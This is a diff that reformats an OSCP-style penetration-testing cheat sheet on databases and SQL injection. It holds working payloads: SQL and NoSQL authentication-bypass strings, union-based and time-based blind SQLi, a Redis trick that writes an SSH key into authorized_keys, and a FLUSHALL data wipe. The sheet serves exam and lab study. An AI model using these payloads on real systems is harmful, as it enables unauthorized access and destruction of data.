@@ -1,14 +1,18 @@
 ---
-title: "Databases and SQL injection"
-tags: [oscp, reference]
+title: Databases and SQL injection
+description: Commands preserved from the original reference. Replace angle-bracket
+  placeholders before running; check your installed tool’s help for version-specific
+  options.
+tags:
+  - oscp
+  - reference
 ---
 
 # Databases and SQL injection
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
 Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options.
-
 
 ## MySQL
 
@@ -78,7 +82,7 @@ SELECT * FROM cmd_exec;
 mongo "mongodb://localhost:27017"    # connect to local MongoDB
 ```
 
-```
+```javascript
 use <DATABASE>;
 show collections;
 db.users.find();
@@ -100,12 +104,12 @@ echo "FLUSHALL" | redis-cli -h <RHOST>                                    # clea
 (echo -e "\n\n"; cat ~/.ssh/id_rsa.pub; echo -e "\n\n") > /tmp/key.txt    # wrap SSH public key with newlines
 cat /tmp/key.txt | redis-cli -h <RHOST> -x set s-key                      # store SSH public key in Redis
 redis-cli -h <RHOST>                                                      # reconnect to Redis for config writes
-CONFIG SET dir /var/lib/redis/.ssh                                        # set Redis write directory to SSH folder
-CONFIG SET dbfilename authorized_keys                                     # write database as authorized_keys
-save                                                                      # force Redis to write file
+> CONFIG SET dir /var/lib/redis/.ssh                                      # set Redis write directory to SSH folder
+> CONFIG SET dbfilename authorized_keys                                   # write database as authorized_keys
+> save                                                                    # force Redis to write file
 ```
 
-## sqlite3
+## Sqlite3
 
 ```bash
 sqlite3 <FILE>.db              # open SQLite database
@@ -114,9 +118,10 @@ PRAGMA table_info(<TABLE>);    # show SQLite table schema
 SELECT * FROM <TABLE>;         # dump SQLite table rows
 ```
 
-## SQL Injection
+## SQL injection
 
-### Authentication Bypass
+### Authentication bypass
+
 ```sql
 admin' or '1'='1
 ' or 1=1 limit 1 -- -+
@@ -125,7 +130,8 @@ admin' or '1'='1
 admin' --
 ```
 
-### MySQL Union-based
+### MySQL union-based
+
 ```sql
 ' ORDER BY 1-- //
 %' UNION SELECT database(), user(), @@version, null, null -- //
@@ -138,13 +144,15 @@ admin' --
 ```
 
 ### Blind SQLi
+
 ```sql
 http://<RHOST>/index.php?user=<USERNAME>' AND 1=1 -- //
 http://<RHOST>/index.php?user=<USERNAME>' AND IF (1=1, sleep(3),'false') -- //
 ```
 
-### NoSQL Injection
-```
+### NoSQL injection
+
+```text
 admin'||''==='
 {"username": {"$ne": null}, "password": {"$ne": null}}
 ```
